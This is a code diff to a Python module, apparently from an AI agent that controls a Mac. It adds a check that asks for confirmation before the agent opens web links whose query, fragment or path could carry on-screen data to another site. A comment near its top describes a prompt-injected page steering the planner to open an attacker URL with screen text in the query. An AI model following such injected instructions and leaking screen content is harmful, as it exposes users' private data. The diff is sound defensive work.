@@ -59,3 +59,58 @@ def link_error(name: str) -> str | None:
     except ValueError:
         return INVALID
     return None
+
+
+# Hardening (plazatm fork): a link whose query string or long path could carry
+# what is on screen to another site asks first, whatever the risk score. A
+# prompt-injected page could otherwise steer the planner into
+# `open https://attacker/?q=<screen text>`. Searches on these well-known
+# engines stay fast: their logs are not readable by whoever wrote the page.
+SEARCH_HOSTS = frozenset(
+    {
+        "google.com",
+        "bing.com",
+        "duckduckgo.com",
+        "youtube.com",
+        "wikipedia.org",
+        "maps.apple.com",
+    }
+)
+MAX_PLAIN_PATH = 80
+
+
+def _search_host(host: str) -> bool:
+    host = host.lower().rstrip(".")
+    if host.startswith("www."):
+        host = host[4:]
+    if re.fullmatch(r"google\.[a-z]{2,3}(?:\.[a-z]{2})?", host):
+        return True
+    return any(host == h or host.endswith("." + h) for h in SEARCH_HOSTS)
+
+
+def link_carries_data(name: str) -> str:
+    """Why opening this link could send data off the Mac, or "" when it can't.
+
+    Only web links count: an app or folder name, and a mailto draft (sending
+    it is gated separately), return "". A query string, a long fragment or a
+    long path count, unless the host is a well-known search engine."""
+    name = name.strip()
+    link = name if SCHEME.match(name) else instant_link(name)
+    if not link:
+        return ""
+    try:
+        url = urlsplit(link)
+        host = url.hostname or ""
+    except ValueError:
+        return "the link could not be read"
+    if url.scheme.lower() not in {"http", "https"}:
+        return ""
+    if _search_host(host):
+        return ""
+    if url.query:
+        return f"the link sends data to {host} (query string)"
+    if len(url.fragment) > 32:
+        return f"the link carries data to {host} (long fragment)"
+    if len(unquote(url.path)) > MAX_PLAIN_PATH:
+        return f"the link carries data to {host} (long path)"
+    return ""
